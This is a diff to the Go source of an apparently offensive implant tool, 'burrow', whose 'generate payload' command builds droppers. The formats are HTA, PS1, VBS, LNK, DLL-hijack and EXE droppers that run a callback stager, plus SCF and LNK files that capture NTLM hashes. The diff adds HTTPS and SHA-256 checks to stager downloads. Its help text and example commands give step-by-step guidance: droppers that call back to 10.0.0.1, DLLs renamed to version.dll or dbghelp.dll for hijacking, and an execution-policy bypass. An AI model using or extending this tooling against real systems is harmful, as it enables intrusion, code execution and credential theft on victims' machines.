@@ -82,7 +82,7 @@ Examples:
 var generatePayloadCmd = &cobra.Command{
 	Use:   "payload",
 	Short: "Generate deployment payload (HTA/BAT/PS1/VBS/LNK/SCF/DLL/BIN)",
-	Long: `Generate a deployment payload that downloads and executes the burrow stager.
+	Long: `Generate a deployment payload that securely delivers and executes the burrow stager.
 
 Payload types:
   hta  - HTML Application (run via mshta.exe or double-click)
@@ -91,31 +91,31 @@ Payload types:
   vbs  - VBScript (run via wscript.exe or cscript.exe)
   lnk  - Windows shortcut (execution or hash capture via icon UNC path)
   scf  - Shell Command File (NTLM hash capture when browsed in Explorer)
-  dll  - DLL hijack payload (drop in application directory, auto-executes stager)
+  dll  - Embedded DLL hijack payload (drop in application directory, auto-executes stager)
 
-bin  - Shellcode EXE payload (standalone executable with embedded or downloaded stager)
+  bin  - Standalone EXE payload with an embedded stager
 
 For hta/bat/ps1/vbs/lnk: --server is required (burrow agent callback address).
 For scf: --callback is required (IP for NTLM hash capture via Responder).
 For lnk: --server for execution, --callback for hash capture, or both.
-For dll: --server (download mode) or --embed (embedded stager) is required.
-For bin: --server (download mode) or --embed (embedded stager) is required.
+For dll/bin: --embed is required; native download mode is disabled.
 
 Use --embed to embed a stager binary directly in the payload (no download needed).
-Use --stager to reference a stager binary for download-based payloads.
+Download payloads default to HTTPS and require either --download-sha256 or
+--stager, which computes the expected digest from a local trusted binary.
+Plain HTTP additionally requires --allow-insecure-download.
 
 DLL hijack payloads:
   The DLL type generates a Windows DLL that spawns a background thread on load.
-  In download mode (--server): the DLL downloads the stager from the specified
-  URL and executes it. In embedded mode (--embed): the DLL extracts and runs
-  the embedded stager binary. Drop the DLL in the target application's directory
-  renamed to match a DLL the application loads (e.g., version.dll).
+  The DLL extracts and runs the embedded stager binary. Drop the DLL in the
+  target application's directory renamed to match a DLL the application loads
+  (e.g., version.dll).
 
   Common DLL hijack targets: version.dll, dbghelp.dll, msi.dll
 
 Examples:
-  # HTA dropper (downloads stager from attacker HTTP)
-  burrow generate payload --type hta --server 10.0.0.1:11601 --fp AB:CD:EF:01:23:45:67:89 -o payload.hta
+  # HTA dropper (downloads stager over HTTPS and verifies its digest)
+  burrow generate payload --type hta --server 10.0.0.1:11601 --stager build/stager-windows-amd64.exe --fp AB:CD:EF:01:23:45:67:89 -o payload.hta
 
   # PowerShell in-memory dropper with embedded stager
   burrow generate payload --type ps1 --server 10.0.0.1:11601 --embed build/stager-windows-amd64.exe -o payload.ps1
@@ -127,10 +127,7 @@ Examples:
   burrow generate payload --type lnk --callback 10.0.0.1 -o Documents.lnk
 
   # LNK for execution + hash capture
-  burrow generate payload --type lnk --server 10.0.0.1:11601 --fp AB:CD:EF --callback 10.0.0.1 -o Documents.lnk
-
-  # DLL hijack (download mode) — rename to version.dll and drop in app directory
-  burrow generate payload --type dll --server 10.0.0.1:11601 --dll-name version.dll -o version.dll
+  burrow generate payload --type lnk --server 10.0.0.1:11601 --stager build/stager-windows-amd64.exe --fp AB:CD:EF --callback 10.0.0.1 -o Documents.lnk
 
   # DLL hijack (embedded stager) — no HTTP server needed
   burrow generate payload --type dll --embed build/stager-windows-amd64.exe --dll-name version.dll -o version.dll
@@ -138,16 +135,13 @@ Examples:
   # BIN shellcode EXE (embedded stager) — standalone executable
   burrow generate payload --type bin --embed build/stager-windows-amd64.exe -o payload.exe
 
-  # BIN shellcode EXE (download mode) — downloads stager from server
-  burrow generate payload --type bin --server 10.0.0.1:11601 -o payload.exe`,
-	Example: `  burrow generate payload --type hta --server 10.0.0.1:11601 --fp AB:CD:EF -o payload.hta
+`,
+	Example: `  burrow generate payload --type hta --server 10.0.0.1:11601 --stager stager.exe --fp AB:CD:EF -o payload.hta
   burrow generate payload --type ps1 --server 10.0.0.1:11601 --embed stager.exe -o payload.ps1
   burrow generate payload --type scf --callback 10.0.0.1 -o capture.scf
   burrow generate payload --type lnk --callback 10.0.0.1 -o Documents.lnk
-  burrow generate payload --type dll --server 10.0.0.1:11601 --dll-name version.dll -o version.dll
   burrow generate payload --type dll --embed stager.exe --dll-name dbghelp.dll -o dbghelp.dll
-  burrow generate payload --type bin --embed stager.exe -o payload.exe
-  burrow generate payload --type bin --server 10.0.0.1:11601 -o payload.exe`,
+  burrow generate payload --type bin --embed stager.exe -o payload.exe`,
 	Run: func(cmd *cobra.Command, args []string) {
 		ptype, _ := cmd.Flags().GetString("type")
 		server, _ := cmd.Flags().GetString("server")
@@ -157,22 +151,26 @@ Examples:
 		callback, _ := cmd.Flags().GetString("callback")
 		download, _ := cmd.Flags().GetString("download")
 		embed, _ := cmd.Flags().GetString("embed")
+		downloadSHA256, _ := cmd.Flags().GetString("download-sha256")
+		allowInsecureDownload, _ := cmd.Flags().GetBool("allow-insecure-download")
 		stager, _ := cmd.Flags().GetString("stager")
 		output, _ := cmd.Flags().GetString("output")
 		dllName, _ := cmd.Flags().GetString("dll-name")
 
 		cfg := payload.Config{
-			Type:        payload.PayloadType(ptype),
-			Server:      server,
-			Fingerprint: fp,
-			Transport:   transport,
-			NoTLS:       noTLS,
-			Callback:    callback,
-			Download:    download,
-			Embed:       embed,
-			Stager:      stager,
-			Output:      output,
-			DLLName:     dllName,
+			Type:                  payload.PayloadType(ptype),
+			Server:                server,
+			Fingerprint:           fp,
+			Transport:             transport,
+			NoTLS:                 noTLS,
+			Callback:              callback,
+			Download:              download,
+			DownloadSHA256:        downloadSHA256,
+			AllowInsecureDownload: allowInsecureDownload,
+			Embed:                 embed,
+			Stager:                stager,
+			Output:                output,
+			DLLName:               dllName,
 		}
 
 		data, err := payload.Generate(cfg)
@@ -209,39 +207,13 @@ func printUsageHint(cfg payload.Config, filename string) {
 		}
 		fmt.Printf("[*] Drop %s in SMB share — triggered when user browses or double-clicks\n", filename)
 	case payload.TypeDLL:
-		if cfg.Server != "" {
-			dlURL := cfg.Download
-			if dlURL == "" {
-				host := cfg.Server
-				if idx := strings.LastIndex(cfg.Server, ":"); idx != -1 {
-					host = cfg.Server[:idx]
-				}
-				dlURL = fmt.Sprintf("http://%s/stager.exe", host)
-			}
-			fmt.Printf("[*] DLL hijack payload — download mode (downloads stager from %s)\n", dlURL)
-			fmt.Printf("[*] Drop in application directory as %s\n", cfg.DLLName)
-		} else {
-			fmt.Printf("[*] DLL hijack payload — embedded mode (stager embedded in DLL)\n")
-			fmt.Printf("[*] Drop in application directory as %s\n", cfg.DLLName)
-		}
+		fmt.Printf("[*] DLL hijack payload — embedded mode (stager embedded in DLL)\n")
+		fmt.Printf("[*] Drop in application directory as %s\n", cfg.DLLName)
 		fmt.Printf("[*] Common DLL hijack targets: version.dll, dbghelp.dll, msi.dll\n")
 	case payload.TypeBIN:
-		if cfg.Server != "" {
-			dlURL := cfg.Download
-			if dlURL == "" {
-				host := cfg.Server
-				if idx := strings.LastIndex(cfg.Server, ":"); idx != -1 {
-					host = cfg.Server[:idx]
-				}
-				dlURL = fmt.Sprintf("http://%s/stager.exe", host)
-			}
-			fmt.Printf("[*] Shellcode EXE payload — download mode (downloads stager from %s)\n", dlURL)
-			fmt.Printf("[*] Deploy and execute directly: %s\n", filename)
-		} else {
-			fmt.Printf("[*] Shellcode EXE payload — embedded mode (stager embedded in EXE)\n")
-			fmt.Printf("[*] Deploy and execute directly: %s\n", filename)
-			fmt.Printf("[*] Or serve via HTTP and download to target\n")
-		}
+		fmt.Printf("[*] Shellcode EXE payload — embedded mode (stager embedded in EXE)\n")
+		fmt.Printf("[*] Deploy and execute directly: %s\n", filename)
+		fmt.Printf("[*] Or serve via HTTPS and download to target\n")
 	case payload.TypePS1:
 		fmt.Printf("[*] Execute: powershell -ExecutionPolicy Bypass -File %s\n", filename)
 		if cfg.Embed != "" {
@@ -284,9 +256,11 @@ func init() {
 	generatePayloadCmd.Flags().String("transport", "raw", "Transport protocol for agent callback (raw, ws)")
 	generatePayloadCmd.Flags().Bool("no-tls", false, "Disable TLS for agent callback")
 	generatePayloadCmd.Flags().String("callback", "", "IP[:port] for NTLM hash capture (SCF/LNK icon path)")
-	generatePayloadCmd.Flags().String("download", "", "URL to download stager binary from (default: http://<server-host>/stager.exe)")
+	generatePayloadCmd.Flags().String("download", "", "URL to download stager binary from (default: https://<server-host>/stager.exe)")
+	generatePayloadCmd.Flags().String("download-sha256", "", "Expected SHA-256 digest of downloaded stager binary")
+	generatePayloadCmd.Flags().Bool("allow-insecure-download", false, "Allow an explicit HTTP download URL (SHA-256 verification remains required)")
 	generatePayloadCmd.Flags().String("embed", "", "Path to stager binary to embed in payload (base64)")
-	generatePayloadCmd.Flags().String("stager", "", "Path to stager binary for download-and-execute mode")
+	generatePayloadCmd.Flags().String("stager", "", "Path to expected stager binary for computing its download SHA-256")
 	generatePayloadCmd.Flags().StringP("output", "o", "", "Output file path (default: stdout)")
 	generatePayloadCmd.Flags().String("dll-name", "", "Output filename for DLL payloads (e.g., version.dll, dbghelp.dll)")
 	generatePayloadCmd.MarkFlagRequired("type")
